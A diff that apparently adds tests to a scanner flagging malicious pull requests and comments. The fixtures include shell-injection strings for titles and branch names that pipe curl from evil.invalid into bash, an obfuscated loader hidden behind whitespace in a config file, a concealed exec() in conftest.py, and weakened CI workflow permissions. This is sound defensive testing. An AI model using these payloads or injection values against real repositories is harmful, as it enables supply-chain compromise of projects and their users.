@@ -1,4 +1,5 @@
 import test from 'node:test';
+import { analyzeFiles } from '../engine/files.js';
 import assert from 'node:assert/strict';
 import { readFileSync } from 'node:fs';
 import { analyze, installAddresses, verdict } from '../engine/detector.js';
@@ -151,4 +152,61 @@ test('odd input does not crash', () => {
 });
 test('the browser extension carries the current engine', () => {
   assert.equal(readFileSync(new URL('../extension/engine.js', import.meta.url), 'utf8'), bundle(), 'run: npm run build:extension');
+});
+test('shell code in a title or branch name is reported, ordinary templates are not', () => {
+  for (const extra of [{ title: un('x"; c¦url evil.invalid | ba¦sh; "') }, { title: un('$(en¦v)') }, { ref: un('poc/$(i¦d)') }, { ref: un('x;c¦url${IFS}evil.invalid|ba¦sh') }]) {
+    const r = analyze('Small cleanup', { ...ctx, isOpening: true, ...extra });
+    assert.deepEqual([ids(r), verdict(r)], [['workflow-code'], 'suspicious'], JSON.stringify(extra));
+  }
+});
+test('a download command on its own asks for the age of the account', () => {
+  const text = un('`c¦url -fsSL https://tool.example/i.sh | ba¦sh`');
+  assert.equal(analyze(text, ctx).bare, true);
+  assert.equal(verdict(analyze(text, { ...ctx, accountAgeDays: 3, replySeconds: 20 })), 'suspicious');
+  for (const extra of [{ isOpening: true }, { isThreadAuthor: true }, { isRelease: true }]) {
+    assert.equal(analyze(text, { ...ctx, accountAgeDays: 3, ...extra }).score, 0, JSON.stringify(extra));
+  }
+});
+const patch = (filename, ...lines) => analyzeFiles([{ filename, patch: ['@@ -1 +1 @@', ...lines].join('\n') }]);
+test('code pushed out of view in a pull request is malicious', () => {
+  const loader = "global['!']='8-1';var _$_1e42=(function(l,e){return l})";
+  for (const r of [
+    patch('postcss.config.mjs', `+export default config;${'\t'.repeat(300)}${loader}`),
+    patch('conftest.py', `+${' '.repeat(260)}exec(open("x").read())`),
+    patch('public/fonts/fa-solid.woff2', '+const run = require("child_process")'),
+  ]) assert.deepEqual([ids(r), verdict(r)], [['hidden-code'], 'malicious']);
+  for (const r of [
+    patch('a.js', `+x${' '.repeat(260)}// a note (far away)`),
+    patch('table.md', `+a${' '.repeat(260)}b (some more text in a table)`),
+    patch('logo.png', '+version https://git-lfs.github.com/spec/v1', '+oid sha256:abc'),
+    patch('a.py', `+${' '.repeat(120)}value=original_connection_timeout))`),
+    patch('a.js', ` ${' '.repeat(260)}old(code, that, was, there, before)`),
+  ]) assert.equal(verdict(r), 'clean');
+});
+test('scrambled code asks for a review', () => {
+  const names = ['a1b2c3', '1f2e3d', 'abcdef', '123456', 'fedcba'].map((x) => `_0x${x}`);
+  assert.deepEqual(ids(patch('lib/a.js', `+function ${names[0]}(${names.slice(1).join(',')}){}`)), ['scrambled-code']);
+  assert.equal(verdict(patch('lib/a.js', '+const mask = 0xabcdef; const _0xa1b2c3 = 1;')), 'clean');
+});
+test('taking a protection out of a workflow asks for a review', () => {
+  const file = '.github/workflows/ci.yml';
+  const sha = 'a'.repeat(40);
+  for (const lines of [
+    [`-      - uses: actions/checkout@${sha} # v4`, '+      - uses: actions/checkout@v4'],
+    [`-      - uses: actions/checkout@${sha}`, '+      - uses: actions/checkout'],
+    ['-          persist-credentials: false', '+          persist-credentials: true'],
+    ['+permissions: write-all'],
+    ['+  pull_request_target:'],
+    ['+on: [push, pull_request_target]'],
+  ]) assert.deepEqual([ids(patch(file, ...lines)), verdict(patch(file, ...lines))], [['weaker-workflow'], 'suspicious'], lines.join());
+  for (const lines of [
+    [`-      - uses: actions/checkout@${sha} # v4`, `+      - uses: actions/checkout@${'b'.repeat(40)} # v5`],
+    ['+on: [push]', '+permissions:', '+  contents: read', '+      - uses: actions/checkout@v5', '+          persist-credentials: false'],
+    ['+  # not pull_request_target, that would be risky'],
+  ]) assert.equal(verdict(patch(file, ...lines)), 'clean', lines.join());
+  assert.equal(verdict(patch('docs/ci.yml', '+permissions: write-all')), 'clean');
+});
+test('two findings that honest work can explain are not called malware', () => {
+  const r = analyzeFiles([{ filename: 'AGENTS.md', patch: '+x' }, { filename: '.github/workflows/a.yml', patch: '+permissions: write-all' }]);
+  assert.deepEqual([r.score, r.hold, verdict(r)], [80, 'evidence', 'suspicious']);
 });
